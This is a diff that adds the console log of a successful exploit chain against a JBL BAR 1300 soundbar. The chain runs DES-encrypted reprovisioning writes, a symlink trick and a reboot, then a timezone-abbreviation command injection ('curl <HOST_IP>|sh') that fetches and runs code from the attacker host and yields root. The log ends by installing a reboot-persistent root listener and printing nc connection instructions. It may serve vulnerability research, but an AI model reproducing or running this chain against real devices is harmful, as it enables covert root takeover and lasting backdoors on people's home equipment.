@@ -1,0 +1,72 @@
+[*] Target: <SPEAKER_IP>   Host IP: <HOST_IP>
+[*] Querying device via mTLS API...
+[+] Device: JBL BAR 1300 | firmware 25.52.31.80.00 | serial <SERIAL> | uuid <DEVICE_UUID>
+[*] TZ abbreviation (25 bytes): "'&curl\t<HOST_IP>|sh;#"
+[*] Crafted TZif license size: 158 bytes; DES token length: 192 base64 chars
+[*] HTTP callback server: local port 8080 (port 80 redirected via iptables)
+[*] Stage 1/4: setAP2Reprovision (DES-ECB write of crafted TZif to /data/etc/license)...
+[*] setAP2Reprovision response: {'error_code': '0'}
+[*] Stage 2/4: setSysSetting relative path (symlink /data/localtime -> crafted TZif)...
+[*] setSysSetting response: {'error_code': '0'}
+[*] Stage 3/4: re-arming the AP2 reboot timer after setSysSetting...
+[*] setAP2Reprovision re-arm response: {'error_code': '0'}
+[*] Stage 3/4: waiting for target reboot so setup-wamp re-reads the crafted TZif...
+[*] Waiting for target HTTPS port 443 to go down (expected automatic reboot)...
+[*] Target is offline; waiting for it to boot back up (the DHCP IPv4 address may change)...
+[*] Target HTTPS port is back up after 33.4s.
+[*] Waiting for mTLS API to come back after reboot...
+[*] Post-reboot API ready (uuid now 'TZif2XXX\nYYYYYYYYYYY').
+[*] Stage 4/4: uploadDeviceLog (%Z filename formatting)...
+[+] Received root verification callback (125 bytes)
+[*] Generated file_name: "<MAC_HEX>_default_<MAC_HEX>_<SERIAL>_2026-Dec-19_00-27-56_'&curl\t<HOST_IP>|sh;#.tgz"
+[+] Expected TZ abbreviation is present in the generated filename.
+[*] Root verification callback:
+uid=0(root) gid=0(root)
+Linux audiocast_<suffix> 5.4.86 #1 SMP PREEMPT Wed Dec 24 07:53:42 UTC 2025 armv7l GNU/Linux
+27.84 76.00
+[*] Root command output:
+uid=0(root) gid=0(root)
+Linux audiocast_<suffix> 5.4.86 #1 SMP PREEMPT Wed Dec 24 07:53:42 UTC 2025 armv7l GNU/Linux
+28.90 77.90
+[*] Restoring original /data/localtime and /data/etc/license via root agent...
+[*] Restore output:
+RESTORE_DONE
+-rwxrwxr-x 1  100 users 331 Dec 18 19:27 /data/etc/license
+lrwxrwxrwx 1 root root   36 Dec 18 19:27 /data/localtime -> /usr/share/zoneinfo/Region/CityB
+lrwxrwxrwx 1 root root   36 Dec 18 19:27 /data/localtime.bak -> /usr/share/zoneinfo/Region/CityB
+lrwxrwxrwx 1 root root   36 Dec 18 19:27 /data/share/chrome/localtime -> /usr/share/zoneinfo/Region/CityB
+2026-12-18 19:27:58 EST
+[+] Original device UUID restored: <DEVICE_UUID>
+[*] Installing reboot-persistent token-gated root listener on port 12345...
+[*] Persistence installer output:
+INSTALL_DONE
+tcp        0      0 0.0.0.0:12345           0.0.0.0:*               LISTEN
+[+] Persistent listener verified on <SPEAKER_IP>:12345
+[*] Listener check output:
+bash: no job control in this shell
+bash-3.2# id; echo PERSISTENCE_OK; cat /proc/uptime
+uid=0(root) gid=0(root)
+PERSISTENCE_OK
+34.30 91.17
+bash-3.2# exit
+exit
+[*] Rebooting target through persistent listener and verifying it returns...
+[*] Target is rebooting; waiting for it to return...
+[+] Target rebooted and persistent root listener returned!
+[*] Post-reboot listener output:
+bash: no job control in this shell
+bash-3.2# id; echo PERSISTENCE_OK; cat /proc/uptime
+uid=0(root) gid=0(root)
+PERSISTENCE_OK
+28.60 76.12
+bash-3.2# exit
+exit
+
+[+] Procedure completed successfully on <SPEAKER_IP>.
+    Persistent root listener : <SPEAKER_IP>:12345
+    Token                    : <TOKEN>
+    Connect (send token + newline first):
+      nc <SPEAKER_IP> 12345
+      # or use a small Python socket client
+    Setup-wamp TZ cache cleared by post-install reboot verification.
+    Reboot verification: PASSED
